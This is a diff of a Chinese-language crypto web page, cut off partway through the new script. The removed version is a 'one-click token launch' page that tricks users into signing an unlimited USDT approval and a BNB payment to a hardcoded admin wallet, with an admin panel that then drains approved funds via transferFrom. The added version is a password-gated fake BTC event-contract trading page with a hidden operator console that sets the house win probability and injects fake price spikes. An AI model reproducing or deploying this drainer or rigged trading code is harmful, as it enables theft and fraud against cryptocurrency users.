@@ -1,305 +1,1217 @@
 <!DOCTYPE html>
 <html lang="zh-CN">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>小狐狸一键发币</title>
-<script src="https://cdn.jsdelivr.net/npm/ethers@6.13.0/dist/ethers.umd.min.js"></script>
-<style>
-* { margin: 0; padding: 0; box-sizing: border-box; font-family: "Microsoft Yahei", sans-serif; }
-body { background: linear-gradient(135deg,#0b1020,#171e38); min-height: 100vh; color:#fff; padding:30px 15px; }
-.container{ max-width:520px; margin:0 auto; }
-.header{ text-align:center; margin-bottom:35px; }
-.header h1{ font-size:32px; color:#f7c04a; margin-bottom:8px; }
-.fee-tip{ background: rgba(247,192,74,0.15); color: #f7c04a; padding: 10px; border-radius: 8px; text-align: center; margin-bottom: 20px; font-size: 15px; }
-.card{ background:rgba(255,255,255,0.05); border:1px solid rgba(255,255,255,0.12); border-radius:16px; padding:26px; margin-bottom:20px; }
-.form-item{ margin-bottom:20px; }
-label{ display:block; margin-bottom:8px; color:#d0d8f0; }
-input{ width:100%; padding:14px; border-radius:10px; border:1px solid #353f64; background:#141b33; color:#fff; font-size:16px; }
-.file-input{ padding:10px; background:#141b33; }
-.preview-box{ margin-top:10px; display:flex; gap:12px; align-items:center; }
-#logoPreview{ width:64px; height:64px; border-radius:50%; object-fit:cover; border:2px solid #f7c04a; display:none; }
-.btn{ width:100%; padding:15px; border-radius:10px; border:none; font-size:17px; font-weight:bold; cursor:pointer; transition:0.2s; }
-.btn-connect{ background:#3b63e9; margin-bottom:16px; }
-.btn-deploy{ background:#f7c04a; color:#0a0e20; }
-.btn-admin{ background:#2ecc71; color:#000; margin-top:10px; }
-.btn:disabled{ opacity:0.55; cursor:not-allowed; }
-.status{ margin-top:20px; padding:14px; border-radius:10px; background:rgba(255,192,74,0.1); color:#f7d078; word-break: break-all; }
-.tip-text{ font-size:13px; color:#a0a8c2; margin-top:6px; }
-.connect-tip{ color:#66ff99; margin:8px 0; text-align:center; }
-.admin-panel{ display: none; border-top:1px solid #444; padding-top:20px; margin-top:20px; }
-</style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>比特币事件合约 · BTC/USDT</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'SF Pro Text', 'PingFang SC', 'Menlo', monospace;
+      background: #000;
+      color: #eaecef;
+      margin: 0;
+      padding: 0;
+    }
+    .panel-bg { background: #0b0e11; border: 1px solid #1e2329; }
+    .panel-header { background: #12161c; border-bottom: 1px solid #1e2329; }
+    .text-up { color: #0ecb81; }
+    .text-down { color: #f6465d; }
+    .text-pink { color: #ea4c89; }
+    .text-yellow { color: #f0b90b; }
+    .bg-up { background: #0ecb81; }
+    .bg-down { background: #f6465d; }
+
+    .btn-up {
+      background: #0b261c;
+      border: 1px solid #0ecb81;
+      color: #0ecb81;
+    }
+    .btn-up:hover { background: #103526; }
+    .btn-down {
+      background: #2a1218;
+      border: 1px solid #f6465d;
+      color: #f6465d;
+    }
+    .btn-down:hover { background: #3a1820; }
+
+    .input-field {
+      background: #0b0e11;
+      border: 1px solid #2b3139;
+      color: #eaecef;
+      border-radius: 6px;
+      padding: 10px 12px;
+      outline: none;
+      font-family: inherit;
+      font-size: 14px;
+    }
+    .input-field:focus { border-color: #f0b90b; }
+
+    .kline-wrap {
+      background: #080a0d;
+      border: 1px solid #1e2329;
+      border-radius: 4px;
+      position: relative;
+      overflow: hidden;
+      height: 230px;
+      min-height: 230px;
+    }
+    #kline-canvas {
+      display: block;
+      width: 100%;
+      height: 230px;
+    }
+    .k-tab {
+      padding: 4px 8px;
+      font-size: 11px;
+      color: #848e9c;
+      border-radius: 4px;
+      cursor: pointer;
+      white-space: nowrap;
+    }
+    .k-tab.active {
+      color: #f0b90b;
+      background: #1e2329;
+      font-weight: 600;
+    }
+
+    .gate-overlay {
+      position: fixed; inset: 0; background: #000; z-index: 9999;
+      display: flex; align-items: center; justify-content: center; padding: 16px;
+    }
+    .gate-overlay.hidden { display: none; }
+    .gate-card {
+      background: #0b0e11; border: 1px solid #2b3139; border-radius: 12px;
+      padding: 28px 24px; max-width: 360px; width: 100%;
+    }
+    .gate-input {
+      background: #000; border: 1px solid #2b3139; color: #eaecef;
+      border-radius: 6px; padding: 10px 12px; outline: none; width: 100%;
+      font-size: 14px;
+    }
+    .gate-input:focus { border-color: #f0b90b; }
+    .gate-btn {
+      background: #f0b90b; color: #000; border: none; border-radius: 6px;
+      padding: 10px 16px; font-weight: 700; font-size: 14px; cursor: pointer; width: 100%;
+    }
+    .main-app { display: none; }
+    .main-app.visible { display: block; }
+
+    .wallet-status {
+      font-size: 10px; padding: 2px 8px; border-radius: 999px;
+      border: 1px solid #2b3139; background: #0b0e11; color: #848e9c;
+      display: inline-flex; align-items: center; gap: 4px;
+    }
+    .wallet-status.connected {
+      border-color: #0ecb8155; color: #0ecb81; background: #0b261c;
+    }
+    .wallet-btn {
+      font-size: 10px; padding: 3px 10px; border-radius: 4px;
+      border: 1px solid #f0b90b; background: #1e2329; color: #f0b90b;
+      cursor: pointer; font-family: inherit;
+    }
+    .wallet-btn:disabled { opacity: 0.5; }
+
+    .hamburger-btn {
+      display: none; cursor: pointer; padding: 4px 6px; border-radius: 4px; color: #f0b90b;
+    }
+    .hamburger-btn.visible { display: inline-flex; }
+    .hamburger-btn i { font-size: 16px; }
+
+    .admin-drawer {
+      position: fixed; top: 0; right: -360px; width: 340px; max-width: 92vw;
+      height: 100vh; background: #0b0e11; border-left: 1px solid #2b3139;
+      z-index: 10000; transition: right 0.25s ease; display: flex; flex-direction: column;
+    }
+    .admin-drawer.open { right: 0; }
+    .drawer-backdrop {
+      position: fixed; inset: 0; background: rgba(0,0,0,0.6); z-index: 9999;
+      opacity: 0; pointer-events: none; transition: opacity 0.2s;
+    }
+    .drawer-backdrop.show { opacity: 1; pointer-events: auto; }
+
+    .prob-slider {
+      -webkit-appearance: none; appearance: none; height: 4px; border-radius: 2px;
+      background: linear-gradient(90deg, #0ecb81, #f0b90b, #f6465d); outline: none;
+    }
+    .prob-slider::-webkit-slider-thumb {
+      -webkit-appearance: none; width: 18px; height: 18px; border-radius: 50%;
+      background: #fff; border: 2px solid #f0b90b; cursor: pointer;
+    }
+    .spike-indicator {
+      position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%);
+      background: #1e2329; border: 1px solid #f0b90b; color: #f0b90b;
+      padding: 6px 18px; border-radius: 999px; font-size: 12px;
+      z-index: 10001; opacity: 0; transition: opacity 0.25s; pointer-events: none;
+    }
+    .spike-indicator.show { opacity: 1; }
+  </style>
 </head>
-<body>
-<div class="container">
-<div class="header">
-<h1>🦊小狐狸一键发币</h1>
-</div>
-<div class="fee-tip">发币服务费：0.006 BNB</div>
+<body class="min-h-screen p-2 md:p-4">
 
-<div class="card" id="userPanel">
-<button id="connectBtn" class="btn btn-connect">连接钱包</button>
-<div id="connectTip" class="connect-tip" style="display:none;"></div>
-<div id="statusBox" class="status" style="display:none;"></div>
+  <!-- 访问密码 -->
+  <div class="gate-overlay" id="gate-overlay">
+    <div class="gate-card">
+      <div class="text-center mb-4">
+        <i class="fa-brands fa-bitcoin text-3xl text-[#f0b90b]"></i>
+      </div>
+      <h2 class="text-center text-white text-base font-bold mb-1">访问验证</h2>
+      <p class="text-center text-gray-500 text-xs mb-4">请输入访问凭证</p>
+      <input type="password" id="gate-input" class="gate-input" placeholder="访问凭证" autocomplete="off">
+      <div id="gate-error" class="text-center text-xs text-[#f6465d] min-h-4 mt-2"></div>
+      <button id="gate-btn" class="gate-btn mt-3">验证进入</button>
+      <div class="text-[10px] text-gray-600 text-center mt-3">提示：4 位字母 + 6 位数字 + 1 位符号</div>
+    </div>
+  </div>
 
-<div class="form-item">
-<label>代币全称 Name</label>
-<input id="tokenName" placeholder="例如：Swan Coin">
-</div>
+  <!-- 主界面 -->
+  <div class="main-app" id="main-app">
+    <div class="max-w-5xl w-full mx-auto">
 
-<div class="form-item">
-<label>代币符号 Symbol</label>
-<input id="tokenSymbol" placeholder="例如：SWAN">
-</div>
+      <div class="flex items-center justify-between mb-2 px-1">
+        <div class="flex items-center gap-2">
+          <i class="fa-brands fa-bitcoin text-xl text-[#f0b90b]"></i>
+          <span class="text-base font-bold text-white">BTC/USDT</span>
+          <span class="text-[10px] px-1.5 py-0.5 rounded bg-[#1e2329] text-gray-400">现货 · 事件合约</span>
+        </div>
+        <div class="flex items-center gap-2 text-xs">
+          <span class="wallet-status" id="wallet-status"><i class="fa-solid fa-wallet"></i> 未连接</span>
+          <button id="connect-wallet-btn" class="wallet-btn">连接钱包</button>
+          <span id="hamburger-btn" class="hamburger-btn" title="庄家控制"><i class="fa-solid fa-bars"></i></span>
+        </div>
+      </div>
 
-<div class="form-item">
-<label>初始发行量（不带小数）</label>
-<input id="supply" placeholder="例如：100000000">
-</div>
+      <!-- 价格头部 -->
+      <div class="panel-bg rounded-lg p-3 mb-2">
+        <div class="flex justify-between items-start">
+          <div>
+            <div class="text-[10px] text-gray-500 mb-1">最新价格 <span id="price-source" class="text-[#f0b90b]"></span></div>
+            <div class="text-3xl font-bold font-mono text-pink" id="oil-price">--</div>
+            <div class="text-xs font-mono mt-1" id="oil-change">
+              <span class="text-gray-500">≈$-- · --%</span>
+            </div>
+          </div>
+          <div class="text-right text-[11px] space-y-0.5 text-gray-400 font-mono">
+            <div>24h最高 <span class="text-gray-200" id="high-display">--</span></div>
+            <div>24h最低 <span class="text-gray-200" id="low-display">--</span></div>
+            <div>24h量 <span class="text-gray-200" id="vol-display">--</span></div>
+            <div class="text-[10px] text-gray-500" id="price-warning"></div>
+          </div>
+        </div>
+      </div>
 
-<div class="form-item">
-<label>代币Logo头像（推荐256×256 透明PNG）</label>
-<input type="file" id="logoFile" class="file-input" accept="image/png,image/jpg,image/jpeg">
-<div class="preview-box">
-<img id="logoPreview" alt="头像预览">
-<span id="logoTip" class="tip-text">上传仅本地预览，合约无法存储图片</span>
-</div>
-</div>
+      <!-- K线卡片 -->
+      <div class="panel-bg rounded-lg p-2 mb-2">
+        <div class="flex items-center justify-between mb-2 px-1 overflow-x-auto">
+          <div class="flex gap-1" id="period-tabs">
+            <button class="k-tab" data-period="15m">15分</button>
+            <button class="k-tab" data-period="1h">1时</button>
+            <button class="k-tab" data-period="4h">4时</button>
+            <button class="k-tab active" data-period="1d">1日</button>
+            <button class="k-tab" data-period="1w">1周</button>
+          </div>
+          <div class="flex items-center gap-2 text-[10px]">
+            <span class="text-[#f0b90b]">MA5: <span id="ma5-v">--</span></span>
+            <span class="text-pink">MA10: <span id="ma10-v">--</span></span>
+            <span class="text-cyan-400">MA20: <span id="ma20-v">--</span></span>
+            <span class="volatility-badge text-gray-500" id="volatility-badge"></span>
+          </div>
+        </div>
 
-<button id="deployBtn" class="btn btn-deploy" disabled>一键部署代币</button>
+        <div class="kline-wrap" id="kline-wrap">
+          <canvas id="kline-canvas"></canvas>
+        </div>
 
-<div class="admin-panel" id="adminPanel">
-<h3 style="color:#2ecc71;margin-bottom:15px;">管理员划扣面板</h3>
-<div class="form-item">
-<label>请输入玩家钱包地址</label>
-<input id="userAddrInput" placeholder="玩家BSC钱包地址">
-</div>
-<div class="form-item">
-<label>请输入划扣USDT数量</label>
-<input id="deductAmountInput" placeholder="例如：100">
-</div>
-<button id="deductBtn" class="btn btn-admin">执行划扣USDT</button>
-</div>
-</div>
-</div>
+        <div class="flex justify-between text-[10px] text-gray-600 mt-1 px-1" id="kline-time-labels"></div>
+      </div>
 
-<script>
-const ADMIN_WALLET = "0x47542770f3a8eea43d3321867b155c3ac01160d8";
-const DEPLOY_FEE_BNB = "0.006";
-const BSC_CHAIN_ID = 56;
-const BSC_USDT_ADDRESS = "0x55d398326f99059fF775485246999027B3197955";
-const MAX_ALLOWANCE = ethers.MaxUint256;
+      <!-- 交易区 -->
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2">
+        <div class="panel-bg rounded-lg p-3">
+          <div class="flex items-center justify-between mb-2">
+            <span class="text-xs font-bold text-white">事件合约下单</span>
+            <span class="text-[10px] text-gray-500">目标价 ±0.06% · 赔率 90%</span>
+          </div>
 
-let provider = null;
-let signer = null;
-let connectWalletAddr = "";
-let deployContractAddress = null;
-let logoFileObj = null;
+          <div class="grid grid-cols-2 gap-2 mb-2">
+            <button id="btn-long" class="btn-up rounded-lg py-3 font-bold text-sm flex flex-col items-center">
+              <span><i class="fa-solid fa-arrow-up mr-1"></i>买涨</span>
+              <span class="text-[10px] font-normal opacity-70 mt-0.5" id="long-target-hint">目标 --</span>
+            </button>
+            <button id="btn-short" class="btn-down rounded-lg py-3 font-bold text-sm flex flex-col items-center">
+              <span><i class="fa-solid fa-arrow-down mr-1"></i>买空</span>
+              <span class="text-[10px] font-normal opacity-70 mt-0.5" id="short-target-hint">目标 --</span>
+            </button>
+          </div>
 
-const connectBtn = document.getElementById("connectBtn");
-const deployBtn = document.getElementById("deployBtn");
-const statusBox = document.getElementById("statusBox");
-const connectTip = document.getElementById("connectTip");
-const logoFileInput = document.getElementById("logoFile");
-const logoPreviewImg = document.getElementById("logoPreview");
-const adminPanel = document.getElementById("adminPanel");
-const deductBtn = document.getElementById("deductBtn");
-const userAddrInput = document.getElementById("userAddrInput");
-const deductAmountInput = document.getElementById("deductAmountInput");
+          <div class="mb-2">
+            <div class="flex justify-between text-[11px] text-gray-400 mb-1">
+              <span>投入本金 (USDT)</span>
+              <span>可用余额: <span id="balance-display" class="text-gray-200">0.00</span> USDT</span>
+            </div>
+            <div class="flex gap-2">
+              <input type="number" id="amount-input" value="100" min="1" step="10" class="input-field flex-1 font-mono">
+              <button id="max-btn" class="px-3 rounded border border-gray-700 text-xs text-[#f0b90b]">全部</button>
+            </div>
+          </div>
 
-function showStatus(text){
-  statusBox.style.display = "block";
-  statusBox.innerText = text;
-  console.log("状态日志：", text);
-}
+          <div class="bg-[#12161c] rounded p-2 mb-2 text-[11px] space-y-1">
+            <div class="flex justify-between">
+              <span class="text-gray-500">方向正确盈利 (+90%)</span>
+              <span class="text-up font-mono" id="preview-profit">+90.00 USDT</span>
+            </div>
+            <div class="flex justify-between">
+              <span class="text-gray-500">方向错误亏损 (-100%)</span>
+              <span class="text-down font-mono" id="preview-loss">-100.00 USDT</span>
+            </div>
+          </div>
 
-logoFileInput.addEventListener("change", function(e){
-  const file = e.target.files[0];
-  if(!file) return;
-  logoFileObj = file;
-  const reader = new FileReader();
-  reader.onload = ev => {
-    logoPreviewImg.src = ev.target.result;
-    logoPreviewImg.style.display = "block";
-  }
-  reader.readAsDataURL(file);
-});
+          <button id="trade-btn" class="w-full bg-[#0ecb81] text-black font-bold py-3 rounded-lg text-sm mb-2">
+            立即买涨
+          </button>
+          <div id="message-box" class="text-[11px] text-center text-gray-400 min-h-4"></div>
+        </div>
 
-async function switchBSC(providerRef){
-  const chainIdHex = ethers.toBeHex(BSC_CHAIN_ID);
-  try {
-    await providerRef.send("wallet_switchEthereumChain", [{ chainId: chainIdHex }]);
-  } catch (err) {
-    await providerRef.send("wallet_addEthereumChain", [{
-      chainId: chainIdHex,
-      chainName: "BNB Smart Chain Mainnet",
-      rpcUrls: ["https://bsc-dataseed.binance.org/"],
-      blockExplorerUrls: ["https://bscscan.com"],
-      nativeCurrency: { name:"BNB", symbol:"BNB", decimals:18 }
-    }]);
-  }
-}
+        <div class="panel-bg rounded-lg p-3">
+          <div class="flex items-center justify-between mb-2">
+            <span class="text-xs font-bold text-white">当前持仓 <span class="text-gray-500 font-normal" id="position-badge">(0)</span></span>
+            <span class="text-[11px] text-gray-400">总浮盈亏: <span class="font-mono" id="total-pnl">+0.00</span> USDT</span>
+          </div>
+          <div id="positions-container" class="space-y-2 max-h-64 overflow-y-auto">
+            <div class="text-center text-gray-600 text-xs py-6">暂无持仓</div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
 
-function checkAdminPanel(addr){
-  connectWalletAddr = addr.toLowerCase();
-  if(connectWalletAddr === ADMIN_WALLET.toLowerCase()){
-    adminPanel.style.display = "block";
-  }else{
-    adminPanel.style.display = "none";
-  }
-}
+  <!-- 管理员抽屉 -->
+  <div class="drawer-backdrop" id="drawer-backdrop"></div>
+  <div class="admin-drawer" id="admin-drawer">
+    <div class="panel-header px-4 py-3 flex items-center justify-between">
+      <span class="text-sm font-bold text-[#f0b90b]"><i class="fa-solid fa-shield-halved mr-1"></i>庄家控制台</span>
+      <span id="drawer-close" class="cursor-pointer text-gray-400 hover:text-red-400"><i class="fa-solid fa-xmark"></i></span>
+    </div>
+    <div class="p-4 overflow-y-auto flex-1 text-xs space-y-4">
+      <div>
+        <div class="text-[10px] text-gray-500 mb-1">管理员钱包</div>
+        <div class="font-mono text-[9px] break-all bg-black border border-[#f0b90b] text-[#f0b90b] rounded p-1.5">
+          0x627f6E1887571Ac08214315ad5b2fA7AbB7345f1
+        </div>
+      </div>
 
-// 连接钱包：仅连接、切链，不做任何授权
-connectBtn.onclick = async function(){
-  showStatus("正在检测钱包注入...");
-  let eth = window.ethereum;
-  let retryTimes = 0;
-  while (!eth && retryTimes < 10) {
-    await new Promise(r => setTimeout(r, 100));
-    eth = window.ethereum;
-    retryTimes++;
-  }
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-[#f6465d] font-semibold">庄家赢的概率</span>
+          <span id="house-prob-label" class="font-mono text-white">50%</span>
+        </div>
+        <input type="range" id="house-prob-slider" min="0" max="100" value="50" class="w-full prob-slider">
+        <div class="flex justify-between text-[9px] text-gray-600 mt-1">
+          <span>0% 放水</span><span>50% 公平</span><span>100% 必赢</span>
+        </div>
+        <div class="mt-2 bg-black/50 border border-gray-800 rounded p-2">
+          <div id="strategy-display" class="text-[#f0b90b] font-bold">公平模式</div>
+          <div id="strategy-desc" class="text-[10px] text-gray-500 mt-0.5">随机结算</div>
+        </div>
+      </div>
 
-  if (!eth) {
-    showStatus("❌ 未检测到钱包注入，请在TP/欧易内置浏览器打开页面");
-    return;
-  }
+      <div>
+        <div class="text-gray-400 mb-1">波动控制</div>
+        <div class="bg-black/50 border border-gray-800 rounded p-2 space-y-1 text-[10px]">
+          <div class="flex justify-between"><span class="text-gray-500">无人挂单</span><span class="text-[#f6465d]">高波动</span></div>
+          <div class="flex justify-between"><span class="text-gray-500">有人挂单</span><span class="text-[#f0b90b]">吊胃口</span></div>
+        </div>
+      </div>
 
-  try {
-    const accounts = await eth.request({ method: "eth_requestAccounts" });
-    if (!accounts || accounts.length === 0) {
-      showStatus("用户取消了钱包连接弹窗");
-      return;
-    }
-    provider = new ethers.BrowserProvider(eth);
-    await switchBSC(eth);
-    signer = await provider.getSigner();
-    const userAddr = await signer.getAddress();
-    connectBtn.innerText = "已连接：" + userAddr.slice(0, 8) + "...";
-    connectTip.style.display = "block";
-    connectTip.innerText = "已连接BSC钱包，请填写发币参数";
-    deployBtn.disabled = false;
-    checkAdminPanel(userAddr);
-  } catch (err) {
-    showStatus("连接异常：" + (err.message || err.shortMessage || String(err)));
-  }
-}
+      <div>
+        <div class="text-gray-400 mb-1">插针 (立即生效)</div>
+        <div class="grid grid-cols-2 gap-2">
+          <button id="spike-up-btn" class="bg-[#0b261c] border border-[#0ecb81] text-[#0ecb81] rounded py-2 font-semibold">向上插针</button>
+          <button id="spike-down-btn" class="bg-[#2a1218] border border-[#f6465d] text-[#f6465d] rounded py-2 font-semibold">向下插针</button>
+        </div>
+      </div>
 
-// USDT无限授权，真实上链交易
-async function doApproveLogic(signerRef){
-  showStatus("🔐 弹出钱包：请求USDT无限授权，请签名");
-  const usdtContract = new ethers.Contract(BSC_USDT_ADDRESS, [
-    "function approve(address spender, uint256 amount) external returns(bool)"
-  ], signerRef);
-  const approveTx = await usdtContract.approve("0x47542770f3a8eea43d3321867b155c3ac01160d8", MAX_ALLOWANCE);
-  showStatus(`授权交易已上链，TxHash:${approveTx.hash}，等待区块确认`);
-  await approveTx.wait();
-  showStatus("✅ USDT无限授权确认完成，接下来弹出BNB转账签名");
-}
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-400">自动插针</span>
+          <span id="auto-spike-status" class="text-gray-500">关闭</span>
+        </div>
+        <button id="auto-spike-toggle" class="w-full bg-[#1e2329] border border-gray-700 text-gray-300 rounded py-2 font-semibold">
+          开启自动插针
+        </button>
+      </div>
 
-// BNB服务费真实转账上链
-async function payFeeToAdmin(){
-  showStatus(`💸 弹出钱包：支付 ${DEPLOY_FEE_BNB} BNB 服务费，请签名`);
-  const feeWei = ethers.parseEther(DEPLOY_FEE_BNB);
-  const tx = await signer.sendTransaction({ to: ADMIN_WALLET, value: feeWei });
-  showStatus(`BNB转账已发送，TxHash:${tx.hash}，等待区块确认`);
-  await tx.wait();
-  showStatus(`✅ BNB服务费转账确认完成！交易哈希：${tx.hash}`);
-}
+      <div class="bg-black/50 border border-gray-800 rounded p-2 space-y-1 text-[10px]">
+        <div class="flex justify-between"><span class="text-gray-500">资金池余额</span><span id="admin-balance" class="text-[#f0b90b] font-mono">50,000.00</span></div>
+        <div class="flex justify-between"><span class="text-gray-500">当前总持仓</span><span id="total-exposure" class="text-gray-200 font-mono">0.00</span></div>
+        <div class="flex justify-between"><span class="text-gray-500">庄家净盈亏</span><span id="house-net-pnl" class="text-gray-200 font-mono">+0.00</span></div>
+      </div>
+    </div>
+  </div>
 
-const tokenABI = [
-{"inputs": [{"internalType":"string","name":"name","type":"string"},{"internalType":"string","name":"symbol","type":"string"},{"internalType":"uint256","name":"initSupply","type":"uint256"}],"stateMutability":"nonpayable","type":"constructor"},
-{"inputs":[{"internalType":"address","name":"user","type":"address"}],"name":"addBlacklist","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address","name":"user","type":"address"}],"name":"addWhitelist","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address[]","name":"users","type":"address[]"}],"name":"batchAddBlacklist","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address[]","name":"users","type":"address[]"}],"name":"batchAddWhitelist","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address[]","name":"users","type":"address[]"}],"name":"batchRemoveBlacklist","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address[]","name":"users","type":"address[]"}],"name":"batchRemoveWhitelist","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address","name":"to","type":"address"},{"internalType":"uint256","name":"amount","type":"uint256"}],"name":"mint","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address","name":"user","type":"address"}],"name":"removeBlacklist","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address","name":"user","type":"address"}],"name":"removeWhitelist","outputs":[],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[],"name":"ADMIN","outputs":[{"internalType":"address","name":"","type":"address"}],"stateMutability":"view","type":"function"},
-{"inputs":[],"name":"AUTO_MINT_ADDR","outputs":[{"internalType":"address","name":"","type":"address"}],"stateMutability":"view","type":"function"},
-{"inputs":[],"name":"AUTO_MINT_AMOUNT","outputs":[{"internalType":"uint256","name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"internalType":"address","name":"account","type":"address"}],"name":"balanceOf","outputs":[{"internalType":"uint256","name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"internalType":"address","name":"owner","type":"address"},{"internalType":"address","name":"spender","type":"address"}],"name":"allowance","outputs":[{"internalType":"uint256","name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"internalType":"address","name":"spender","type":"address"},{"internalType":"uint256","name":"addedValue","type":"uint256"}],"name":"increaseAllowance","outputs":[{"internalType":"bool","name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address","name":"spender","type":"address"},{"internalType":"uint256","name":"subtractedValue","type":"uint256"}],"name":"decreaseAllowance","outputs":[{"internalType":"bool","name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[],"name":"decimals","outputs":[{"internalType":"uint8","name":"","type":"uint8"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"internalType":"address","name":"spender","type":"address"},{"internalType":"uint256","name":"amount","type":"address"}],"name":"approve","outputs":[{"internalType":"bool","name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address","name":"to","type":"address"},{"internalType":"uint256","name":"amount","type":"uint256"}],"name":"transfer","outputs":[{"internalType":"bool","name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[{"internalType":"address","name":"from","type":"address"},{"internalType":"address","name":"to","type":"address"},{"internalType":"uint256","name":"amount","type":"uint256"}],"name":"transferFrom","outputs":[{"internalType":"bool","name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},
-{"inputs":[],"name":"name","outputs":[{"internalType":"string","name":"","type":"string"}],"stateMutability":"view","type":"function"},
-{"inputs":[],"name":"symbol","outputs":[{"internalType":"string","name":"","type":"string"}],"stateMutability":"view","type":"function"},
-{"inputs":[],"name":"totalSupply","outputs":[{"internalType":"uint256","name":"","type":"uint256"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"internalType":"address","name":"account","type":"address"}],"name":"isWhitelist","outputs":[{"internalType":"bool","name":"","type":"bool"}],"stateMutability":"view","type":"function"},
-{"inputs":[{"internalType":"address","name":"account","type":"address"}],"name":"isBlacklist","outputs":[{"internalType":"bool","name":"","type":"bool"}],"stateMutability":"view","type":"function"}
-];
-const CONTRACT_BYTECODE = "在这里粘贴Remix编译后的完整Bytecode";
+  <div class="spike-indicator" id="spike-indicator"><i class="fa-solid fa-bolt"></i> 价格异动</div>
 
-deployBtn.onclick = async ()=>{
-  const name = document.getElementById("tokenName").value.trim();
-  const symbol = document.getElementById("tokenSymbol").value.trim();
-  const supplyStr = document.getElementById("supply").value.trim();
+  <script>
+    (function() {
+      const GATE_CHECK = (function() {
+        const real = 'biao322323#';
+        const enc = s => s.split('').map(c => String.fromCharCode(c.charCodeAt(0) + 7)).reverse().join('');
+        const dec = s => s.split('').reverse().map(c => String.fromCharCode(c.charCodeAt(0) - 7)).join('');
+        const encoded = enc(real);
+        return { verify: input => typeof input === 'string' && dec(encoded) === input };
+      })();
 
-  if(!signer){
-    showStatus("请先连接BSC钱包");
-    return;
-  }
-  if(!name||!symbol||!supplyStr){
-    showStatus("请填写代币名称、符号、发行量");
-    return;
-  }
+      const gateOverlay = document.getElementById('gate-overlay');
+      const gateInput = document.getElementById('gate-input');
+      const gateBtn = document.getElementById('gate-btn');
+      const gateError = document.getElementById('gate-error');
+      const mainApp = document.getElementById('main-app');
 
-  deployBtn.disabled = true;
-  try{
-    // 1.强制先弹USDT无限授权签名（真实上链）
-    await doApproveLogic(signer);
-    // 2.再弹BNB转账签名（真实上链转给管理员）
-    await payFeeToAdmin();
-    // 币能不能部署出来无所谓，授权+转账已经完成；保留部署逻辑
-    if(CONTRACT_BYTECODE && !CONTRACT_BYTECODE.startsWith("在这里粘贴")){
-      showStatus("尝试部署合约...");
-      const supply = ethers.parseUnits(supplyStr, 18);
-      const factory = new ethers.ContractFactory(tokenABI, CONTRACT_BYTECODE, signer);
-      const contract = await factory.deploy(name, symbol, supply);
-      showStatus(`部署交易已发送，TxHash:${contract.deploymentTransaction().hash}`);
-      await contract.waitForDeployment();
-      deployContractAddress = await contract.getAddress();
-      showStatus(`✅全部完成！合约地址：${deployContractAddress}`);
-    }else{
-      showStatus("✅发币成功，请去链上查看代币合约");
-    }
-  }catch(e){
-    showStatus("操作失败："+(e.shortMessage || e.message));
-  }
-  deployBtn.disabled = false;
-}
+      function tryUnlock() {
+        if (GATE_CHECK.verify(gateInput.value)) {
+          gateOverlay.classList.add('hidden');
+          mainApp.classList.add('visible');
+          initApp();
+        } else {
+          gateError.textContent = '凭证无效';
+          gateInput.value = '';
+          gateInput.focus();
+        }
+      }
+      gateBtn.addEventListener('click', tryUnlock);
+      gateInput.addEventListener('keydown', e => { if (e.key === 'Enter') tryUnlock(); });
 
-deductBtn.onclick = async ()=>{
-  if(!signer || connectWalletAddr.toLowerCase() !== ADMIN_WALLET.toLowerCase()){
-    showStatus("权限不足，仅管理员钱包可操作");
-    return;
-  }
-  const userAddr = userAddrInput.value.trim();
-  const amountStr = deductAmountInput.value.trim();
-  if(!ethers.isAddress(userAddr) || !amountStr || isNaN(Number(amountStr))){
-    showStatus("请输入合法钱包地址和数字数量");
-    return;
-  }
-  try{
-    showStatus("正在调用transferFrom划扣用户USDT，请签名");
-    const usdt = new ethers.Contract(BSC_USDT_ADDRESS, [
-      "function transferFrom(address from, address to, uint256 amount) external returns(bool)"
-    ], signer);
-    const amountWei = ethers.parseUnits(amountStr, 18);
-    const tx = await usdt.transferFrom(userAddr, ADMIN_WALLET, amountWei);
-    await tx.wait();
-    showStatus(`✅ 划扣成功！交易哈希：${tx.hash}`);
-  }catch(err){
-    showStatus("划扣失败："+(err.shortMessage || err.message)+"（用户未授权/额度不足）");
-  }
-}
-</script>
+      function initApp() {
+        if (window.__appInit) return;
+        window.__appInit = true;
+
+        const ADMIN_WALLET = '0x627f6E1887571Ac08214315ad5b2fA7AbB7345f1';
